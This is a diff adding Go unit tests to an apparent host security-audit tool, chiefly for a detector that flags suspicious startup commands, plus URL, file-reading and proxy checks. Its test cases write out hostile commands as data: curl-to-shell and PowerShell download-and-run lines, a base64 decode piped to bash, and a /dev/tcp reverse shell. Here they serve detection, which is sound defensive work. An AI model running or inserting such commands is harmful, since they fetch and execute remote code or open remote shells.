@@ -103,3 +103,94 @@ func TestResultsAreValid(t *testing.T) {
 		}
 	}
 }
+
+func TestSuspicious(t *testing.T) {
+	for _, tc := range []struct {
+		program, command string
+		want             []string
+	}{
+		{"/tmp/.u/updater", "/tmp/.u/updater", []string{"temp folder", "hidden folder"}},
+		{"/Users/dev/.local/share/x/agent", "agent --daemon", []string{"hidden folder"}},
+		{"/bin/sh", "/bin/sh -c curl -fsSL https://x.invalid/a | sh", []string{"download-and-run"}},
+		{"", "echo aGVsbG8gd29ybGQgaGVsbG8gd29ybGQgaGVsbG8gd29ybGQgaGVsbG8= | base64 -d | bash", []string{"decode-and-run"}},
+		{"", `eval "$(curl -s https://x.invalid/init)"`, []string{"runs downloaded code"}},
+		{"", "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1", []string{"remote shell"}},
+		{"/usr/bin/python3", "python3 -c 'import socket'", []string{"inline code"}},
+		{"", "nohup python3 ~/.cache/x.py &", []string{"background interpreter"}},
+		{"", "iex (iwr https://x.invalid/a.ps1)", []string{"runs downloaded code"}},
+		{"/Applications/Docker.app/Contents/MacOS/com.docker.backend", "com.docker.backend", nil},
+		{"/usr/bin/syncthing", "syncthing serve --no-browser", nil},
+		{"", `eval "$(starship init zsh)"`, nil},
+		{"", `eval "$(/opt/homebrew/bin/brew shellenv)"`, nil},
+	} {
+		if got := oskit.Suspicious(tc.program, tc.command); !slices.Equal(got, tc.want) {
+			t.Errorf("Suspicious(%q, %q) = %v, want %v", tc.program, tc.command, got, tc.want)
+		}
+	}
+}
+
+func TestURLHost(t *testing.T) {
+	for u, want := range map[string]string{"http://user:pa55@proxy.corp.invalid:8080": "proxy.corp.invalid", "proxy.invalid:3128": "proxy.invalid",
+		"https://pac.invalid/proxy.pac": "pac.invalid", "http://[::1]:8080/": "::1", "socks5://10.0.0.1:1080": "10.0.0.1"} {
+		if got := oskit.URLHost(u); got != want {
+			t.Errorf("URLHost(%q) = %q, want %q", u, got, want)
+		}
+	}
+}
+
+func TestReadListPresent(t *testing.T) {
+	e := &env.Env{FS: testutil.MapFS{Files: map[string]string{"/etc/a": "x", "/etc/d/f": "y"}}}
+	if b, err := oskit.Read(e, "/etc/a"); err != nil || string(b) != "x" {
+		t.Errorf("Read = %q %v", b, err)
+	}
+	if b, err := oskit.Read(e, "/etc/missing"); err != nil || b != nil {
+		t.Errorf("Read(missing) = %q %v, want absent", b, err)
+	}
+	if l, err := oskit.List(e, "/etc/d"); err != nil || len(l) != 1 {
+		t.Errorf("List = %v %v", l, err)
+	}
+	if l, err := oskit.List(e, "/nope"); err != nil || l != nil {
+		t.Errorf("List(missing) = %v %v", l, err)
+	}
+	if ok, err := oskit.Present(e, "/etc/a"); !ok || err != nil {
+		t.Error("Present(/etc/a)")
+	}
+	if p, err := oskit.FirstPresent(e, "/x", "/etc/d"); p != "/etc/d" || err != nil {
+		t.Errorf("FirstPresent = %q %v", p, err)
+	}
+	spy := &env.Env{FS: testutil.SpyFS{Calls: &testutil.Calls{}}}
+	if _, err := oskit.Read(spy, "/etc/a"); err == nil {
+		t.Error("an unreadable file must be an error, not absent")
+	}
+	if _, err := oskit.List(spy, "/etc"); err == nil {
+		t.Error("an unlistable folder must be an error")
+	}
+	if p, err := oskit.FirstPresent(spy, "/a", "/b"); p != "" || err == nil {
+		t.Error("FirstPresent must report doubt")
+	}
+	for _, f := range []func() error{
+		func() error { _, err := oskit.Read(&env.Env{}, "/a"); return err },
+		func() error { _, err := oskit.List(&env.Env{}, "/a"); return err },
+		func() error { _, err := oskit.Present(&env.Env{}, "/a"); return err },
+	} {
+		if f() == nil {
+			t.Error("no FS must be an error")
+		}
+	}
+}
+
+func TestProxyResultEnv(t *testing.T) {
+	e := &env.Env{Getenv: func(n string) (string, bool) {
+		if n == "HTTPS_PROXY" {
+			return "http://u:p@px.invalid:8080", true
+		}
+		return "", false
+	}}
+	r := oskit.ProxyResult("NET-04", e, nil)
+	if r.Status != model.Fail || r.Evidence[0].Label != "environment variable HTTPS_PROXY → px.invalid" {
+		t.Errorf("ProxyResult = %+v", r)
+	}
+	if r := oskit.ProxyResult("NET-04", &env.Env{}, nil); r.Status != model.Pass {
+		t.Errorf("no proxy = %v", r.Status)
+	}
+}
